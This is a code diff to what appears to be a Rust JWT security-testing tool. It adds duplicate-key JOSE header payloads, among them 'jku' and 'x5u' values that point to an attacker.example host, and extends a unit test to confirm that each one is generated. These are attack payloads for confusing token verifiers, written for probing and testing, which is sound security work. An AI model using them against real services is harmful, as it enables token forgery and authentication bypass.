@@ -949,6 +949,9 @@ pub fn generate_duplicate_key_payload(token: &str) -> Result<Vec<String>> {
         r#"{"alg":"none","alg":"HS256","typ":"JWT"}"#,
         r#"{"alg":"HS256","typ":"JWT","typ":"JOSE"}"#,
         r#"{"typ":"JWT","alg":"HS256","kid":"a","kid":"b"}"#,
+        r#"{"alg":"HS256","crit":["b64"],"crit":["x-custom"],"b64":false,"x-custom":"probe"}"#,
+        r#"{"alg":"HS256","jku":"https://trusted.example/jwks","jku":"https://attacker.example/jwks"}"#,
+        r#"{"alg":"RS256","x5u":"https://trusted.example/cert.pem","x5u":"https://attacker.example/cert.pem"}"#,
     ];
 
     let mut payloads = Vec::with_capacity(raw_headers.len() * 2);
@@ -3133,24 +3136,26 @@ mod tests {
     }
 
     #[test]
-    fn test_generate_duplicate_key_payload_has_two_alg_in_raw_header() {
+    fn test_generate_duplicate_key_payload_covers_jose_headers() {
         let payloads = generate_duplicate_key_payload(DUMMY_TOKEN).expect("dup ok");
         assert!(!payloads.is_empty());
         let mut saw_dup_alg = false;
+        let mut saw_dup_crit = false;
+        let mut saw_dup_jku = false;
+        let mut saw_dup_x5u = false;
         for p in &payloads {
             let header_b64 = p.split('.').next().unwrap();
             let raw = URL_SAFE_NO_PAD.decode(header_b64).unwrap();
             let raw_str = String::from_utf8_lossy(&raw);
-            let alg_occurrences = raw_str.matches("\"alg\"").count();
-            if alg_occurrences >= 2 {
-                saw_dup_alg = true;
-                break;
-            }
+            saw_dup_alg |= raw_str.matches("\"alg\"").count() >= 2;
+            saw_dup_crit |= raw_str.matches("\"crit\"").count() >= 2;
+            saw_dup_jku |= raw_str.matches("\"jku\"").count() >= 2;
+            saw_dup_x5u |= raw_str.matches("\"x5u\"").count() >= 2;
         }
-        assert!(
-            saw_dup_alg,
-            "expected at least one header with duplicate alg keys"
-        );
+        assert!(saw_dup_alg, "expected duplicate alg headers");
+        assert!(saw_dup_crit, "expected duplicate crit headers");
+        assert!(saw_dup_jku, "expected duplicate jku headers");
+        assert!(saw_dup_x5u, "expected duplicate x5u headers");
     }
 
     #[test]
